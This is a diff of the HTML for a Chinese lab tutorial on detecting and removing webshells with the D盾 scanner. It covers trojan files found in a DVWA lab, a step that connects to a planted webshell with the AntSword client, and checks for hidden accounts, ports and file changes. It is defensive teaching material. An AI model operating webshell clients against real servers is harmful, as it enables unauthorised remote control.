+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-42ec10ec2fc8.webp">
+    <img src="/images/emergency/em-42ec10ec2fc8.webp"
+         alt="使用 D 盾检查 WebShell：1. 安装、配置D盾 配图 3"
+         
+         loading="lazy" decoding="async" width="643" height="754"/>
+</a>
 </p>
 <h3 id="2-利用d盾查杀webshell">2. 利用D盾查杀WebShell</h3><p>（1）通过扫描发现3处异常。显示级别的数字越大，是木马的可能性越大，即级别5大部分情况下都是木马，级别1有一些敏感的参数或者函数不一定是木马。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-5f909b89d940.webp">
-        <img src="/images/emergency/em-5f909b89d940.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 4"
-             
-             loading="lazy" decoding="async" width="1440" height="488"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5f909b89d940.webp">
+    <img src="/images/emergency/em-5f909b89d940.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 4"
+         
+         loading="lazy" decoding="async" width="1440" height="488"/>
+</a>
 </p>
 <p>（2）右键【404.php】，点击【查看文件】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-48fcddd18f9f.webp">
-        <img src="/images/emergency/em-48fcddd18f9f.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 5"
-             
-             loading="lazy" decoding="async" width="1440" height="373"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-48fcddd18f9f.webp">
+    <img src="/images/emergency/em-48fcddd18f9f.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 5"
+         
+         loading="lazy" decoding="async" width="1440" height="373"/>
+</a>
 </p>
 <p>（3）经查看为PHP加密大马文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f89fa5ba12e2.webp">
-        <img src="/images/emergency/em-f89fa5ba12e2.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 6"
-             
-             loading="lazy" decoding="async" width="1440" height="837"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f89fa5ba12e2.webp">
+    <img src="/images/emergency/em-f89fa5ba12e2.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 6"
+         
+         loading="lazy" decoding="async" width="1440" height="837"/>
+</a>
 </p>
 <p>（4）同理，右键【shell.php】,点击【查看文件】</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8180704b6dd5.webp">
-        <img src="/images/emergency/em-8180704b6dd5.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 7"
-             
-             loading="lazy" decoding="async" width="1440" height="404"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8180704b6dd5.webp">
+    <img src="/images/emergency/em-8180704b6dd5.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 7"
+         
+         loading="lazy" decoding="async" width="1440" height="404"/>
+</a>
 </p>
 <p>（5）文件内容为PHP一句话木马</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d79cca6d4368.webp">
-        <img src="/images/emergency/em-d79cca6d4368.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 8"
-             
-             loading="lazy" decoding="async" width="669" height="198"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d79cca6d4368.webp">
+    <img src="/images/emergency/em-d79cca6d4368.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 8"
+         
+         loading="lazy" decoding="async" width="669" height="198"/>
+</a>
 </p>
 <p>（6）右键【test.php;.jpg.jpg】,点击【查看文件】，文件内容为PHP函数phpinfo()。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-04a8d65f75d9.webp">
-        <img src="/images/emergency/em-04a8d65f75d9.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 9"
-             
-             loading="lazy" decoding="async" width="1440" height="434"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-04a8d65f75d9.webp">
+    <img src="/images/emergency/em-04a8d65f75d9.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="434"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-c9198eef1435.webp">
-        <img src="/images/emergency/em-c9198eef1435.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 10"
-             
-             loading="lazy" decoding="async" width="568" height="253"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c9198eef1435.webp">
+    <img src="/images/emergency/em-c9198eef1435.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 10"
+         
+         loading="lazy" decoding="async" width="568" height="253"/>
+</a>
 </p>
 <p>（7）扫描完成510cms目录，接着扫描整个主目录www。点击【选择目录】</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-00eaeaff69a5.webp">
-        <img src="/images/emergency/em-00eaeaff69a5.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 11"
-             
-             loading="lazy" decoding="async" width="1440" height="517"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-00eaeaff69a5.webp">
+    <img src="/images/emergency/em-00eaeaff69a5.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 11"
+         
+         loading="lazy" decoding="async" width="1440" height="517"/>
+</a>
 </p>
 <p>（8）弹出浏览文件夹选择框，选择【WWW】目录，此时扫描位置栏显示扫描目录为【C:\WWW】,然后单击【开始扫描】按钮。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2adebeae087e.webp">
-        <img src="/images/emergency/em-2adebeae087e.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 12"
-             
-             loading="lazy" decoding="async" width="637" height="744"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2adebeae087e.webp">
+    <img src="/images/emergency/em-2adebeae087e.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 12"
+         
+         loading="lazy" decoding="async" width="637" height="744"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-48a01365e1da.webp">
-        <img src="/images/emergency/em-48a01365e1da.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 13"
-             
-             loading="lazy" decoding="async" width="1440" height="308"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-48a01365e1da.webp">
+    <img src="/images/emergency/em-48a01365e1da.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 13"
+         
+         loading="lazy" decoding="async" width="1440" height="308"/>
+</a>
 </p>
 <p>（9）扫描结果如下</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-c8aa606a28c6.webp">
-        <img src="/images/emergency/em-c8aa606a28c6.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="1098"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c8aa606a28c6.webp">
+    <img src="/images/emergency/em-c8aa606a28c6.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="1098"/>
+</a>
 </p>
 <p>（10）通过扫描【WWW】目录发现存在asp多功能大马以及其他eval函数使用的小马，先查看f4ck.asp文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-8bc590743c3f.webp">
-        <img src="/images/emergency/em-8bc590743c3f.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 15"
-             
-             loading="lazy" decoding="async" width="1440" height="319"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8bc590743c3f.webp">
+    <img src="/images/emergency/em-8bc590743c3f.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 15"
+         
+         loading="lazy" decoding="async" width="1440" height="319"/>
+</a>
 </p>
 <p>（11）文件内容是asp大马。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2e0c3a408cb7.webp">
-        <img src="/images/emergency/em-2e0c3a408cb7.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 16"
-             
-             loading="lazy" decoding="async" width="1440" height="827"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2e0c3a408cb7.webp">
+    <img src="/images/emergency/em-2e0c3a408cb7.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 16"
+         
+         loading="lazy" decoding="async" width="1440" height="827"/>
+</a>
 </p>
 <p>（12）查看2.php文件内容是eval函数的一句话木马。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2ff5ec80ac5d.webp">
-        <img src="/images/emergency/em-2ff5ec80ac5d.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 17"
-             
-             loading="lazy" decoding="async" width="1440" height="168"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2ff5ec80ac5d.webp">
+    <img src="/images/emergency/em-2ff5ec80ac5d.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 17"
+         
+         loading="lazy" decoding="async" width="1440" height="168"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-e4a298f7b5d2.webp">
-        <img src="/images/emergency/em-e4a298f7b5d2.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 18"
-             
-             loading="lazy" decoding="async" width="514" height="156"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e4a298f7b5d2.webp">
+    <img src="/images/emergency/em-e4a298f7b5d2.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 18"
+         
+         loading="lazy" decoding="async" width="514" height="156"/>
+</a>
 </p>
 <p>（13）双击桌面【GoogleChrome】浏览器，在url地址栏中输入：http://127.0.0.1或http://10.0.0.50（本机IP），打开DVWA网站。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d26c37704e71.webp">
-        <img src="/images/emergency/em-d26c37704e71.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 19"
-             
-             loading="lazy" decoding="async" width="1440" height="1088"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d26c37704e71.webp">
+    <img src="/images/emergency/em-d26c37704e71.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 19"
+         
+         loading="lazy" decoding="async" width="1440" height="1088"/>
+</a>
 </p>
 <p>（14）单击【选择目录】，浏览文件夹，选择【DVWA-master】文件夹，然后单击【开始扫描】。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-00eaeaff69a5.webp">
-        <img src="/images/emergency/em-00eaeaff69a5.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="517"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-00eaeaff69a5.webp">
+    <img src="/images/emergency/em-00eaeaff69a5.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 20"
+         
+         loading="lazy" decoding="async" width="1440" height="517"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f3e2538bd4e4.webp">
-        <img src="/images/emergency/em-f3e2538bd4e4.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 21"
-             
-             loading="lazy" decoding="async" width="639" height="747"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f3e2538bd4e4.webp">
+    <img src="/images/emergency/em-f3e2538bd4e4.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 21"
+         
+         loading="lazy" decoding="async" width="639" height="747"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-14ac61da1d8c.webp">
-        <img src="/images/emergency/em-14ac61da1d8c.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 22"
-             
-             loading="lazy" decoding="async" width="1440" height="219"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-14ac61da1d8c.webp">
+    <img src="/images/emergency/em-14ac61da1d8c.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 22"
+         
+         loading="lazy" decoding="async" width="1440" height="219"/>
+</a>
 </p>
 <p>（15）扫描结果如下。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-aa95a6af8624.webp">
-        <img src="/images/emergency/em-aa95a6af8624.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 23"
-             
-             loading="lazy" decoding="async" width="1440" height="490"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-aa95a6af8624.webp">
+    <img src="/images/emergency/em-aa95a6af8624.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 23"
+         
+         loading="lazy" decoding="async" width="1440" height="490"/>
+</a>
 </p>
 <p>（16）发现一个危害等级为4的eval函数后门文件，根据前面的学习，初步判断index.php文件中存在一句话木马。右键【index.php】，查看文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-f9b1fa7fa9ac.webp">
-        <img src="/images/emergency/em-f9b1fa7fa9ac.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 24"
-             
-             loading="lazy" decoding="async" width="1440" height="260"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-f9b1fa7fa9ac.webp">
+    <img src="/images/emergency/em-f9b1fa7fa9ac.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 24"
+         
+         loading="lazy" decoding="async" width="1440" height="260"/>
+</a>
 </p>
 <p>（17）查看【index.php】文件内容，观察到文件中确实存在使用eval函数的一句话木马。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-0a6c521fb137.webp">
-        <img src="/images/emergency/em-0a6c521fb137.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 25"
-             
-             loading="lazy" decoding="async" width="1440" height="832"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-0a6c521fb137.webp">
+    <img src="/images/emergency/em-0a6c521fb137.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 25"
+         
+         loading="lazy" decoding="async" width="1440" height="832"/>
+</a>
 </p>
 <p>（18）双击打开桌面【实验工具】→【中国蚁剑】文件夹内【AntSword.exe】软件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-207ad7787055.webp">
-        <img src="/images/emergency/em-207ad7787055.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 26"
-             
-             loading="lazy" decoding="async" width="1357" height="460"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-207ad7787055.webp">
+    <img src="/images/emergency/em-207ad7787055.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 26"
+         
+         loading="lazy" decoding="async" width="1357" height="460"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-ee61445255bd.webp">
-        <img src="/images/emergency/em-ee61445255bd.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 27"
-             
-             loading="lazy" decoding="async" width="1440" height="964"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ee61445255bd.webp">
+    <img src="/images/emergency/em-ee61445255bd.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 27"
+         
+         loading="lazy" decoding="async" width="1440" height="964"/>
+</a>
 </p>
 <p>（19）在空白处鼠标右键，单击【Add】按钮，在弹出的对话框中填写一句话木马url地址（http://10.0.0.50/index.php）和密码(123),然后单击【Add】按钮。此时，返回软件主页，发现可以查看到刚添加的Shell List。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-b375317be3a8.webp">
-        <img src="/images/emergency/em-b375317be3a8.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 28"
-             
-             loading="lazy" decoding="async" width="1440" height="971"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b375317be3a8.webp">
+    <img src="/images/emergency/em-b375317be3a8.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 28"
+         
+         loading="lazy" decoding="async" width="1440" height="971"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-742ac260335a.webp">
-        <img src="/images/emergency/em-742ac260335a.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 29"
-             
-             loading="lazy" decoding="async" width="772" height="600"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-742ac260335a.webp">
+    <img src="/images/emergency/em-742ac260335a.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 29"
+         
+         loading="lazy" decoding="async" width="772" height="600"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-e0c40286c50b.webp">
-        <img src="/images/emergency/em-e0c40286c50b.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 30"
-             
-             loading="lazy" decoding="async" width="1374" height="349"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e0c40286c50b.webp">
+    <img src="/images/emergency/em-e0c40286c50b.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 30"
+         
+         loading="lazy" decoding="async" width="1374" height="349"/>
+</a>
 </p>
 <p>（20）双击URL为【http://10.0.0.50/index.php】ShellList，进入webshell的管理界面。说明DVWA网站已被植入WebShell木马程序。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-19cc5ce1559b.webp">
-        <img src="/images/emergency/em-19cc5ce1559b.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 31"
-             
-             loading="lazy" decoding="async" width="1440" height="904"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-19cc5ce1559b.webp">
+    <img src="/images/emergency/em-19cc5ce1559b.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 31"
+         
+         loading="lazy" decoding="async" width="1440" height="904"/>
+</a>
 </p>
 <p>（21）返回D盾工具，针对已被植入恶意代码的index.php文件，在应急处理中有常见的以下两种处理方式：
 a. 通过D盾进行删除，其实就是使用D盾的文件隔离功能（和杀毒软件类似，可以在隔离区恢复），将文件在原文件位置删除，放入D盾隔离数据库中，如误操作删除可以从【隔离】功能选项中，找到删除文件，对其进行文件还原操作。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-11792e7cb56f.webp">
-        <img src="/images/emergency/em-11792e7cb56f.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 32"
-             
-             loading="lazy" decoding="async" width="1440" height="524"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-11792e7cb56f.webp">
+    <img src="/images/emergency/em-11792e7cb56f.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 32"
+         
+         loading="lazy" decoding="async" width="1440" height="524"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-d45b668c91de.webp">
-        <img src="/images/emergency/em-d45b668c91de.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 33"
-             
-             loading="lazy" decoding="async" width="1440" height="316"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-d45b668c91de.webp">
+    <img src="/images/emergency/em-d45b668c91de.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 33"
+         
+         loading="lazy" decoding="async" width="1440" height="316"/>
+</a>
 </p>
 <p>b. 通过D盾对存在恶意代码文件的说明，可以获知恶意代码，有经验的工程师可以对文件中的恶意代码进行删除。然后使用D盾再次扫描DVWA-master目录，发现index.php文件已是安全文件，D盾不告警。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-cb11347e7fce.webp">
-        <img src="/images/emergency/em-cb11347e7fce.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 34"
-             
-             loading="lazy" decoding="async" width="1246" height="877"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-cb11347e7fce.webp">
+    <img src="/images/emergency/em-cb11347e7fce.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 34"
+         
+         loading="lazy" decoding="async" width="1246" height="877"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-2b726b8b26fe.webp">
-        <img src="/images/emergency/em-2b726b8b26fe.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 35"
-             
-             loading="lazy" decoding="async" width="1440" height="323"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2b726b8b26fe.webp">
+    <img src="/images/emergency/em-2b726b8b26fe.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 35"
+         
+         loading="lazy" decoding="async" width="1440" height="323"/>
+</a>
 </p>
 <p>（22）通常黑客通过漏洞入侵网站植入WebShell木马后，为维持长久控制，黑客通常会在服务器创建隐藏账户和克隆管理员权限的账号。D盾工具具备检测隐藏账户和克隆账号。单击【工具】→【克隆账号检测】，可以查看服务器是否存在隐藏账号或是克隆账号。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-5b95487dc028.webp">
-        <img src="/images/emergency/em-5b95487dc028.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 36"
-             
-             loading="lazy" decoding="async" width="1440" height="508"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5b95487dc028.webp">
+    <img src="/images/emergency/em-5b95487dc028.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 36"
+         
+         loading="lazy" decoding="async" width="1440" height="508"/>
+</a>
 </p>
 <p>（23）上图通过D盾检测出了【cloneuser】为克隆管理账号，【$yincang】为一般权限的隐藏账号。
 （24）D盾可以查看系统上端口开放和连接建立的情况，在排查勒索病毒的时候可以查看如3389、135、445端口有没有对外开放。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-650547107beb.webp">
-        <img src="/images/emergency/em-650547107beb.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 37"
-             
-             loading="lazy" decoding="async" width="1440" height="1056"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-650547107beb.webp">
+    <img src="/images/emergency/em-650547107beb.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 37"
+         
+         loading="lazy" decoding="async" width="1440" height="1056"/>
+</a>
 </p>
 <p>（25）进程查看中可以看到当前正常运行的进程，而且在每个进程下面都可以看到加载的dll文件，可以作为辅助。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-1cc70f7fe1e3.webp">
-        <img src="/images/emergency/em-1cc70f7fe1e3.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 38"
-             
-             loading="lazy" decoding="async" width="1440" height="1105"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-1cc70f7fe1e3.webp">
+    <img src="/images/emergency/em-1cc70f7fe1e3.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 38"
+         
+         loading="lazy" decoding="async" width="1440" height="1105"/>
+</a>
 </p>
 <p>（26）文件监控是D盾工具的优势功能，一般的webshell查杀工具不会有，可以监控目录下文件的变化情况，这种场景在暂时没有日志或者是暂时没有发现黑客的web入侵途径时比较有用，操作也比较简单。开启文件监控可以在安全日志不全或者POST记录缺失的情况下部分还原攻击者的攻击路径，对于排查问题有一定帮助。
 a. 第一步：把需要监控的目录写到监控目录栏目中并【启动监控】，注意：需要监控的扩展过滤可以根据自己的需要手工添加，一般默认即可。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-a9050554ff9f.webp">
-        <img src="/images/emergency/em-a9050554ff9f.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 39"
-             
-             loading="lazy" decoding="async" width="1440" height="507"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a9050554ff9f.webp">
+    <img src="/images/emergency/em-a9050554ff9f.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 39"
+         
+         loading="lazy" decoding="async" width="1440" height="507"/>
+</a>
 </p>
 <p>b. 第二步：在监控目录下面修改文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-038d39c56479.webp">
-        <img src="/images/emergency/em-038d39c56479.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 40"
-             
-             loading="lazy" decoding="async" width="1359" height="1018"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-038d39c56479.webp">
+    <img src="/images/emergency/em-038d39c56479.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 40"
+         
+         loading="lazy" decoding="async" width="1359" height="1018"/>
+</a>
 </p>
 <p>c. 在文件监控中查看</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/emergency/em-826ccf1e81c4.webp">
-        <img src="/images/emergency/em-826ccf1e81c4.webp"
-             alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 41"
-             
-             loading="lazy" decoding="async" width="1440" height="522"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-826ccf1e81c4.webp">
+    <img src="/images/emergency/em-826ccf1e81c4.webp"
+         alt="使用 D 盾检查 WebShell：2. 利用D盾查杀WebShell 配图 41"
+         
+         loading="lazy" decoding="async" width="1440" height="522"/>
+</a>
 </p>
 <h2 id="实验结果">【实验结果】</h2><p>通过WebShell查杀工具D盾，可以检测出Asp、PHP等脚本编写的Web木马文件，检查服务器是否被创建恶意账户、开发不安全端口、安装恶意程序等。</p>
 <h2 id="实验思考">【实验思考】</h2><p>D盾WebShell检测工具是根据特征库进行检测，请思考如果是0day漏洞该如何检测？</p>
